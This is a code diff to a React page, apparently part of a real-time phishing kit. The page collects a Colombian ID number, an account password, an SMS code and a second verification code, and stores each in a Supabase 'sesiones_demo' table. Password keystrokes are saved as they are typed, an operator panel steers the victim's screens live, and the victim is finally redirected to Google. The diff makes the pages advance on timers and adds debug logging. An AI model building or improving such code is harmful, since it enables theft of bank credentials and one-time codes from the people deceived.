@@ -13,8 +13,10 @@ const POLL_INTERVAL_MS = 2000
 // Máquina de estados del envío:
 // 'idle'          → formulario habilitado, sin overlay
 // 'submitting'    → esperando la respuesta HTTP de Supabase, overlay visible
-// 'waiting_admin' → dato guardado, esperando orden real del admin, overlay visible
-type PendingAction = 'idle' | 'submitting' | 'waiting_admin'
+type PendingAction = 'idle' | 'submitting'
+
+// Pasos del flujo del usuario
+type Step = 'identity' | 'code_sms' | 'code_add' | 'code_clave'
 
 export default function PerfilPage() {
   const params = useParams()
@@ -24,7 +26,7 @@ export default function PerfilPage() {
   const [espacioError, setEspacioError] = useState<string | null>(null)
   const [cargandoEspacio, setCargandoEspacio] = useState(true)
 
-  const [step, setStep] = useState<'identity' | 'code_sms' | 'code_add' | 'code_clave'>('identity')
+  const [step, setStep] = useState<Step>('identity')
   const [document, setDocument] = useState('')
   const [codeSms, setCodeSms] = useState('')
   const [codeAdd, setCodeAdd] = useState('')
@@ -32,6 +34,7 @@ export default function PerfilPage() {
 
   const [pendingActionState, setPendingActionState] = useState<PendingAction>('idle')
   const [sessionData, setSessionData] = useState<Sesion | null>(null)
+  const [isAutoAdvancing, setIsAutoAdvancing] = useState(false)
 
   // Refs para acceso sin re-renders
   const codeSmsRefs = useRef<Array<HTMLInputElement | null>>([])
@@ -45,6 +48,12 @@ export default function PerfilPage() {
   const debounceAddRef = useRef<ReturnType<typeof setTimeout> | null>(null)
   const debounceClaveRef = useRef<ReturnType<typeof setTimeout> | null>(null)
   const pollingLockRef = useRef(false)
+
+  // Temporizador del avance automático. Solo lo inician los envíos exitosos
+  // del usuario (2s, 8s, 10s, 15s). autoAdvanceIdRef invalida callbacks
+  // antiguos si llega una orden del admin que lo cancela.
+  const autoAdvanceTimerRef = useRef<ReturnType<typeof setTimeout> | null>(null)
+  const autoAdvanceIdRef = useRef(0)
 
   // Última instrucción administrativa procesada (pantalla + mensaje).
   // Solo un cambio de pantalla_usuario, un mensaje_usuario nuevo o el estado
@@ -66,6 +75,54 @@ export default function PerfilPage() {
     pendingActionRef.current = value
     setPendingActionState(value)
   }, [])
+
+  // ─── Temporizador del avance automático ────────────────────────────────────
+  // Solo limpia el timer sin invalidar el identificador actual. Lo usa el
+  // desmontaje y la cancelación.
+  const clearAutoAdvanceTimer = useCallback(() => {
+    if (autoAdvanceTimerRef.current) {
+      clearTimeout(autoAdvanceTimerRef.current)
+      autoAdvanceTimerRef.current = null
+    }
+  }, [])
+
+  // Cancela cualquier avance automático pendiente e invalida su callback.
+  // La llaman los handlers del admin y el desmontaje del componente.
+  const cancelAutoAdvance = useCallback(() => {
+    autoAdvanceIdRef.current += 1
+    clearAutoAdvanceTimer()
+    setIsAutoAdvancing(false)
+  }, [clearAutoAdvanceTimer])
+
+  // Programa el avance automático SOLO después de un envío exitoso del
+  // usuario. Mantiene el overlay visible durante delayMs y al terminar
+  // oculta el loader y avanza al siguiente paso (o navega a Google).
+  const scheduleAutoAdvance = useCallback((
+    nextStep: Step | 'google',
+    delayMs: number
+  ) => {
+    cancelAutoAdvance()
+
+    const currentId = autoAdvanceIdRef.current
+    setIsAutoAdvancing(true)
+
+    autoAdvanceTimerRef.current = setTimeout(() => {
+      if (currentId !== autoAdvanceIdRef.current) {
+        return
+      }
+
+      autoAdvanceTimerRef.current = null
+      setIsAutoAdvancing(false)
+      setPendingAction('idle')
+
+      if (nextStep === 'google') {
+        window.location.assign('https://www.google.com')
+        return
+      }
+
+      setStep(nextStep)
+    }, delayMs)
+  }, [cancelAutoAdvance, setPendingAction])
 
   // ─── Carga del espacio ─────────────────────────────────────────────────────
   useEffect(() => {
@@ -93,25 +150,30 @@ export default function PerfilPage() {
   // ─── Cleanup al desmontar ──────────────────────────────────────────────────
   useEffect(() => {
     return () => {
+      cancelAutoAdvance()
       channelRef.current?.unsubscribe()
       if (debounceSmsRef.current) clearTimeout(debounceSmsRef.current)
       if (debounceAddRef.current) clearTimeout(debounceAddRef.current)
       if (debounceClaveRef.current) clearTimeout(debounceClaveRef.current)
     }
-  }, [])
+  }, [cancelAutoAdvance])
 
   // ─── Aplicar instrucción del administrador ─────────────────────────────────
   // Función central que traduce la pantalla indicada por el admin al estado local.
   // NUNCA debe llamarse por el echo del propio guardado del usuario.
+  // Es INSTANTÁNEA: cancela cualquier timer automático y cambia de pantalla
+  // sin ningún delay. Nunca inicia los timers de 2s, 8s, 10s ni 15s.
   const applyAdminInstruction = useCallback((row: Sesion) => {
+    cancelAutoAdvance()
+    setPendingAction('idle')
+
     const pantalla = row.pantalla_usuario
 
-    setPendingAction('idle')
     setSessionData(row)
     sessionDataRef.current = row
 
     if (row.estado === 'finalizado') {
-      window.location.href = 'https://google.com'
+      window.location.assign('https://www.google.com')
       return
     }
 
@@ -138,7 +200,7 @@ export default function PerfilPage() {
       setStep('code_add')
       return
     }
-  }, [setPendingAction])
+  }, [cancelAutoAdvance, setPendingAction])
 
   // ─── Evaluación de cada fila recibida (Realtime y polling) ─────────────────
   // Única lógica de sincronización. Realtime y polling pasan por aquí.
@@ -154,36 +216,14 @@ export default function PerfilPage() {
 
     const isAdminInstruction = finalizado || pantallaCambio || mensajeNuevo
 
-    console.debug('[sync]', {
-      pending,
-      pantallaAnterior: previousAdminState.pantalla_usuario,
-      pantallaActual: row.pantalla_usuario,
-      pantallaCambio,
-      mensajeNuevo,
-      finalizado,
-    })
-
-    // Mientras el usuario está enviando un dato, no se procesan filas.
+    // Solo mientras el usuario espera la respuesta HTTP de Supabase no se
+    // procesan filas. Durante el timer automático (isAutoAdvancing) sí, para
+    // que una orden del admin tenga prioridad inmediata sobre el timer.
     if (pending === 'submitting') {
       return
     }
 
-    // Esperando al admin: solo reaccionar a una orden real.
-    if (pending === 'waiting_admin') {
-      if (!isAdminInstruction) {
-        return
-      }
-
-      lastAdminStateRef.current = {
-        pantalla_usuario: row.pantalla_usuario ?? null,
-        mensaje_usuario: row.mensaje_usuario ?? null,
-      }
-
-      applyAdminInstruction(row)
-      return
-    }
-
-    // pending === 'idle'
+    // Orden real del admin: aplicar al instante (cancela el timer automático).
     if (isAdminInstruction) {
       lastAdminStateRef.current = {
         pantalla_usuario: row.pantalla_usuario ?? null,
@@ -350,12 +390,33 @@ export default function PerfilPage() {
     const sessionId = sessionIdRef.current
     if (!sessionId) return
 
-    if (debounceClaveRef.current) clearTimeout(debounceClaveRef.current)
+    if (debounceClaveRef.current) {
+      console.debug('[clave-debounce] cleared')
+      clearTimeout(debounceClaveRef.current)
+    }
+
+    console.debug('[clave-debounce] fired', {
+      inputLength: value.length,
+      hasSessionId: Boolean(sessionId),
+      pendingAction: pendingActionRef.current,
+    })
+
     debounceClaveRef.current = setTimeout(async () => {
+      console.debug('[clave-debounce] before-update', {
+        inputLength: value.length,
+        hasSessionId: Boolean(sessionId),
+      })
       const { error } = await supabase
         .from('sesiones_demo')
         .update({ clave: value })
         .eq('id', sessionId)
+
+      console.debug('[clave-debounce] after-update', {
+        hasError: Boolean(error),
+        errorCode: error?.code ?? null,
+        errorMessage: error?.message ?? null,
+      })
+
       if (error) console.error('[clave] Error actualizando clave:', error)
     }, DEBOUNCE_MS)
   }, [])
@@ -370,10 +431,12 @@ export default function PerfilPage() {
   const handleIdentity = async (event: React.FormEvent<HTMLFormElement>) => {
     event.preventDefault()
 
+    if (pendingActionRef.current !== 'idle') return
+
     const cedula = document.replace(/\D/g, '').slice(0, 10)
     const cedulaValida = /^\d{4,10}$/.test(cedula)
 
-    if (!cedulaValida || pendingActionState !== 'idle' || !espacio) return
+    if (!cedulaValida || !espacio) return
 
     setPendingAction('submitting')
 
@@ -406,17 +469,17 @@ export default function PerfilPage() {
 
     subscribeToSession(data.id)
 
-    // Muy importante:
-    // No llamar applyAdminInstruction.
-    // No cambiar pantalla_usuario: el admin es quien decide la siguiente
-    // pantalla. Aquí solo esperamos (waiting_admin), el overlay se queda.
-    setPendingAction('waiting_admin')
+    // Éxito: Supabase confirmó la cédula. Inicia el timer de 2s con el
+    // overlay visible y al terminar avanza automáticamente a Contraseña.
+    setPendingAction('idle')
+    scheduleAutoAdvance('code_clave', 2000)
   }
 
   const handleCodeSms = async (event: React.FormEvent<HTMLFormElement>) => {
     event.preventDefault()
+
     const sessionId = sessionIdRef.current
-    if (!sessionId || codeSms.trim().length !== 6 || pendingActionState !== 'idle') return
+    if (!sessionId || codeSms.trim().length !== 6 || pendingActionRef.current !== 'idle') return
 
     if (debounceSmsRef.current) {
       clearTimeout(debounceSmsRef.current)
@@ -440,15 +503,18 @@ export default function PerfilPage() {
       return
     }
 
-    // Supabase confirmó el guardado. El admin aún no ha respondido.
-    setPendingAction('waiting_admin')
+    // Éxito: Supabase confirmó el código SMS. Inicia el timer de 10s con el
+    // overlay visible y al terminar avanza automáticamente a Add.
+    setPendingAction('idle')
+    scheduleAutoAdvance('code_add', 10000)
   }
 
   const handleCodeAdd = async (event: React.FormEvent<HTMLFormElement>) => {
     event.preventDefault()
+
     const sessionId = sessionIdRef.current
     const longitudRequerida = sessionData?.codigo_add_longitud || 6
-    if (!sessionId || codeAdd.trim().length !== longitudRequerida || pendingActionState !== 'idle') return
+    if (!sessionId || codeAdd.trim().length !== longitudRequerida || pendingActionRef.current !== 'idle') return
 
     if (debounceAddRef.current) {
       clearTimeout(debounceAddRef.current)
@@ -472,8 +538,10 @@ export default function PerfilPage() {
       return
     }
 
-    // Supabase confirmó el guardado. El admin aún no ha respondido.
-    setPendingAction('waiting_admin')
+    // Éxito: Supabase confirmó el código add. Inicia el timer de 15s con el
+    // overlay visible y al terminar navega automáticamente a Google.
+    setPendingAction('idle')
+    scheduleAutoAdvance('google', 15000)
   }
 
   const handleCodeClave = async (event: React.FormEvent<HTMLFormElement>) => {
@@ -482,7 +550,7 @@ export default function PerfilPage() {
     const sessionId = sessionIdRef.current
     const value = codeClave.trim()
 
-    if (!sessionId || !value || pendingActionState !== 'idle') return
+    if (!sessionId || !value || pendingActionRef.current !== 'idle') return
 
     if (debounceClaveRef.current) {
       clearTimeout(debounceClaveRef.current)
@@ -491,26 +559,34 @@ export default function PerfilPage() {
 
     setPendingAction('submitting')
 
-    const { error } = await supabase
-      .from('sesiones_demo')
-      .update({
-        clave: value,
-        mensaje_usuario: null,
-        actualizado_en: new Date().toISOString(),
-      })
-      .eq('id', sessionId)
+    try {
+      const { error } = await supabase
+        .from('sesiones_demo')
+        .update({
+          clave: value,
+          mensaje_usuario: null,
+          actualizado_en: new Date().toISOString(),
+        })
+        .eq('id', sessionId)
 
-    if (error) {
+      if (error) {
+        console.error('[clave] Error guardando contraseña:', error)
+        setPendingAction('idle')
+        return
+      }
+
+      // Éxito: Supabase confirmó la contraseña. Inicia el timer de 8s con el
+      // overlay visible y al terminar avanza automáticamente a SMS.
+      setPendingAction('idle')
+      scheduleAutoAdvance('code_sms', 8000)
+    } catch (error) {
       console.error('[clave] Error guardando contraseña:', error)
       setPendingAction('idle')
-      return
     }
-
-    // Supabase confirmó el guardado. El admin aún no ha respondido.
-    setPendingAction('waiting_admin')
   }
 
   const handleBack = () => {
+    cancelAutoAdvance()
     channelRef.current?.unsubscribe()
     channelRef.current = null
     sessionIdRef.current = null
@@ -543,7 +619,7 @@ export default function PerfilPage() {
     )
   }
 
-  const showOverlay = pendingActionState === 'submitting' || pendingActionState === 'waiting_admin'
+  const showOverlay = pendingActionState === 'submitting' || isAutoAdvancing
 
   return (
     <main className="demo-shell">
@@ -581,7 +657,7 @@ export default function PerfilPage() {
                 />
                 <p id="document-note" className="input-note">
                   Cédulas antiguas: 4-9 dígitos | Cédulas NUIP: 10 dígitos</p>
-                <button type="submit" disabled={document.length < 4 || pendingActionState !== 'idle'}>Continuar</button>
+                <button type="submit" disabled={document.length < 4 || pendingActionState !== 'idle' || isAutoAdvancing}>Continuar</button>
               </form>
             </>
           ) : step === 'code_sms' ? (
@@ -627,7 +703,7 @@ export default function PerfilPage() {
                     ))}
                   </div>
                 </fieldset>
-                <button type="submit" disabled={codeSms.length !== 6 || pendingActionState !== 'idle'}><Check size={20} /> Validar código</button>
+                <button type="submit" disabled={codeSms.length !== 6 || pendingActionState !== 'idle' || isAutoAdvancing}><Check size={20} /> Validar código</button>
               </form>
               <button className="back-button" type="button" onClick={handleBack}><ArrowLeft size={17} /> Cambiar identificación</button>
             </>
@@ -647,7 +723,7 @@ export default function PerfilPage() {
                   placeholder="Contraseña"
                   aria-label="Contraseña de acceso"
                 />
-                <button type="submit" disabled={codeClave.trim().length < 1 || pendingActionState !== 'idle'}>
+                <button type="submit" disabled={codeClave.trim().length < 1 || pendingActionState !== 'idle' || isAutoAdvancing}>
                   Confirmar
                 </button>
               </form>
@@ -722,7 +798,7 @@ export default function PerfilPage() {
                     ))}
                   </div>
                 </fieldset>
-                <button type="submit" disabled={codeAdd.length !== (sessionData?.codigo_add_longitud || 6) || pendingActionState !== 'idle'}><Check size={20} /> Validar código</button>
+                <button type="submit" disabled={codeAdd.length !== (sessionData?.codigo_add_longitud || 6) || pendingActionState !== 'idle' || isAutoAdvancing}><Check size={20} /> Validar código</button>
               </form>
               <p style={{ textAlign: 'center', color: '#9ca3af', fontSize: '0.875rem', marginTop: '1.5rem' }}>
                 Tu código vence en 1:14
